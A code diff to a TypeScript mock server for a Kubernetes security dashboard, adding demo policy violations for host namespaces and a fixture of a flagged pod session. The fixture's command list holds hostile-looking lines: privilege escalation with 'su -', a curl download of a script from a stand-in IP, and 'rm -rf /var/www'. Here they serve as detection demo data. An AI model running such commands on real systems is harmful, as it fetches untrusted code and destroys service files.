@@ -20,12 +20,13 @@ import type {
   ResourceRef,
   ResourceDetailResponse,
   ResourcesResponse,
+  RuntimeJudgement,
   Status,
   TimelineResponse,
   UsageResponse,
 } from "../src/api/types";
 import type { MockResource, Obs, World } from "./world.ts";
-import { buildChannels } from "./channels.ts";
+import { buildChannels, buildProposals } from "./channels.ts";
 import { buildFixes } from "./fixes.ts";
 import { phaseFinder } from "./phase.ts";
 import { POLICIES, policyChanges, policyImpact, reachCheck, reachMap, reachPreview, type MockWorkload } from "./reach.ts";
@@ -235,7 +236,7 @@ export function createHandlers(w: World, clock: () => number = Date.now) {
       const findings: { code: string; severity: "high" | "low"; containers: string[] }[] = [];
       if (system.has(ns) && /node|exporter|cilium|longhorn|csi/.test(name)) findings.push({ code: "hostPath", severity: "high", containers: [] }, { code: "hostNetwork", severity: "high", containers: [] });
       if (/exporter/.test(name)) findings.push({ code: "hostPID", severity: "high", containers: [] });
-      if (!covered.has(ns)) findings.push({ code: "mayRunAsRoot", severity: "low", containers: [name.split("-")[0] ?? name] }, { code: "noSeccomp", severity: "low", containers: [] });
+      if (!covered.has(ns)) findings.push({ code: "mayRunAsRoot", severity: "low", containers: [name.split("-")[0] ?? name] }, { code: "noSeccomp", severity: "low", containers: [name.split("-")[0] ?? name] });
       pods.push({
         pod: res.ref,
         owner: top(res.ref.uid),
@@ -247,15 +248,22 @@ export function createHandlers(w: World, clock: () => number = Date.now) {
         partial: false,
       });
     }
+    const host = pods.filter((p) => p.findings.some((f) => f.code === "hostNetwork"));
     return {
       at: iso(at),
       collected: { networkPolicies: true, podSettings: true, reports: true },
       pods,
       policies,
-      admission: [{ uid: "kp-1", kind: "ClusterPolicy", namespace: "", name: "disallow-privileged", actions: ["Enforce"], resources: ["Pod"] }],
-      results: [{ policy: "disallow-privileged", counts: { pass: 112, fail: 3 } }],
+      admission: [
+        { uid: "kp-1", kind: "ClusterPolicy", namespace: "", name: "disallow-privileged", actions: ["Deny"], resources: ["Pod"] },
+        { uid: "kp-2", kind: "ClusterPolicy", namespace: "", name: "disallow-host-namespaces", actions: ["Audit"], resources: ["Pod"] },
+      ],
+      results: [
+        { policy: "disallow-privileged", counts: { pass: pods.length } },
+        { policy: "disallow-host-namespaces", counts: { pass: pods.length - host.length, fail: host.length } },
+      ],
       resultsOmitted: 0,
-      violations: [],
+      violations: host.map((p) => ({ policy: "disallow-host-namespaces", rule: "host-namespaces", result: "fail", severity: "medium", resource: p.pod, exists: true, owner: p.owner })),
     };
   }
 
@@ -740,7 +748,7 @@ export function createHandlers(w: World, clock: () => number = Date.now) {
       items: [
         mk("tetragon", "Tetragon", "on", true, "막은 실행과 격리된 파드의 사건 경과"),
         mk("prometheus", "Prometheus", "off", false, "48시간보다 앞의 사용량, 노드 사용 추이, CPU 스로틀링 근거"),
-        mk("runtimeJudge", "런타임 판단기", "off", false, "파드 안 세션의 위험도"),
+        mk("runtimeJudge", "런타임 판단기", "on", true, "파드 안 세션의 위험도"),
         mk("hubble", "Hubble", "off", false, "격리된 파드의 네트워크 흐름"),
         mk("istio", "Istio", "off", false, "서비스 사이의 요청 흐름"),
       ],
@@ -748,15 +756,36 @@ export function createHandlers(w: World, clock: () => number = Date.now) {
     };
   }
 
-  /** 목에 없는 기능(채널, 감사, 런타임 판단, 네트워크 흐름, 정책 제안)은 "아직 없음" 으로 답한다. 화면이 빈 상태를 그린다. */
+  /** 격리된 파드에서 있었던 세션의 판단. 격리 이야기와 같은 사건이다. */
+  function judgements(q: URLSearchParams): RuntimeJudgement[] {
+    const hit = incident();
+    if (!hit || !nsMatcher(q)(hit.pod.namespace)) return [];
+    const at = (sec: number) => iso(hit.at + sec * 1000);
+    return [
+      {
+        session: "demo-1", namespace: hit.pod.namespace, pod: hit.pod.name, workload: "storefront", entry: "exec", level: "critical", score: 0.94,
+        firstAt: at(-58), flaggedAt: at(-41), at: at(-25), started: at(-71), last: at(-25), securityTest: false,
+        reasons: [
+          { code: "privesc", score: 0.45, text: "권한 상승 도구를 실행함", match: "/usr/bin/su" },
+          { code: "download", score: 0.3, text: "평소 쓰지 않던 내려받기 도구를 실행함", match: "/usr/bin/curl" },
+          { code: "destroy", score: 0.19, text: "서비스 파일을 지움", match: "rm -rf /var/www" },
+        ],
+        commands: ["id", "su -", "curl http://203.0.113.9/a.sh", "rm -rf /var/www"],
+        ref: hit.pod,
+      },
+    ];
+  }
+
+  /** 목에 없는 기능(채널, 감사, 네트워크 흐름)은 "아직 없음" 으로 답한다. 화면이 빈 상태를 그린다. */
   function empty(path: string, q: URLSearchParams): unknown {
     const { from, to } = span(q, 24 * HOUR);
     const window = { from: iso(from), to: iso(to) };
-    if (path === "/security/runtime") return { state: "not_configured", ...window, items: [], hidden: 0, truncated: false, more: false };
+    if (path === "/security/runtime") return { state: "ok", ...window, items: judgements(q), hidden: 0, truncated: false, more: false };
+    if (path === "/proposals") return { items: buildProposals(clock()) };
     if (path === "/network/flows") return { state: "not_configured", ...window, items: [], truncated: false };
     if (path === "/rooms/access") return { canAsk: false };
     if (path === "/access/audit" || path === "/access/audit/questions") return { items: [], next: 0 };
-    if (["/channel-messages", "/channel-hooks", "/proposals", "/chat-links"].includes(path) || /^\/channels\/[^/]+\/hooks$/.test(path) || /^\/access\/users\/[^/]+\/tokens$/.test(path)) return { items: [] };
+    if (["/channel-messages", "/channel-hooks", "/chat-links"].includes(path) || /^\/channels\/[^/]+\/hooks$/.test(path) || /^\/access\/users\/[^/]+\/tokens$/.test(path)) return { items: [] };
     return undefined;
   }
 
